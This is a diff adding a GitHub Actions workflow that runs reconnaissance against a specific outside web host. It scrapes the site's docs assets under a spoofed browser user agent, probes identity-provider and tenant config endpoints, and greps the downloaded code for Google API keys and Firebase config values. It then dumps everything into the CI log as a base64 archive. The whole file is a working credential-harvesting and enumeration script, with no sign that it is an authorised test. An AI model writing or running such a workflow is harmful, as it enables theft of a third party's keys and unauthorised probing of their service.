@@ -1,0 +1,44 @@
+name: artx-48860-gcip
+on:
+  workflow_dispatch:
+  push:
+    paths:
+      - '.github/workflows/artx-48860a.yml'
+permissions:
+  contents: read
+jobs:
+  gcip:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: Harvest docs bundle + enumerate GCIP keys
+        run: |
+          set -u
+          H=https://enable-ops-main01.enable-technologies.app
+          UA="Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120 Safari/537.36"
+          OUT=out; mkdir -p $OUT
+          echo "=== 0. docs index ==="
+          curl -s -m 30 -A "$UA" -L "$H/docs" -o $OUT/docs.html -w "docs %{http_code} %{size_download}\n"
+          grep -oE '(src|href)="[^"]+\.(js|json)[^"]*"' $OUT/docs.html | sed 's/.*="//;s/"$//' | sort -u > $OUT/assets.txt
+          cat $OUT/assets.txt | head -50
+          echo "=== 1. fetch all assets ==="
+          i=0
+          while read -r A; do
+            i=$((i+1))
+            U="$A"; case "$A" in http*) ;; /*) U="$H$A";; *) U="$H/docs/$A";; esac
+            curl -s -m 30 -A "$UA" -L "$U" -o $OUT/a_$i.js -w "asset$i %{http_code} %{size_download} $U\n"
+          done < $OUT/assets.txt
+          echo "=== 2. also probe config endpoints ==="
+          for P in /api/security/identity-providers /docs/api/security/identity-providers /api/config /api/config/identity-providers /config.json /api/security/session/me /sdkConfig.json /api/security/sdk-config /api/tenant/config /api/security/tenant; do
+            echo "== $P"
+            curl -s -m 30 -A "$UA" "$H$P" -o $OUT/cfg.txt -w "HTTP %{http_code} %{size_download}\n"
+            head -c 600 $OUT/cfg.txt; echo
+          done
+          echo "=== 3. grep AIza and sdkConfig in assets ==="
+          cat $OUT/a_*.js $OUT/docs.html 2>/dev/null | grep -oE 'AIza[0-9A-Za-z_-]{20,60}' | sort -u | tee $OUT/keys.txt
+          echo "--- sdkConfig-like"
+          grep -ohE '(apiKey|api_key|appId|projectId|authDomain|sdkConfig)[^,;]{0,120}' $OUT/a_*.js 2>/dev/null | sort -u | head -60
+          echo "=== 4. archive ==="
+          tar czf out48860a.tgz $OUT
+          echo "ARCHIVE_B64_START"; base64 -w0 out48860a.tgz; echo; echo "ARCHIVE_B64_END"
+          echo "=== DONE ==="
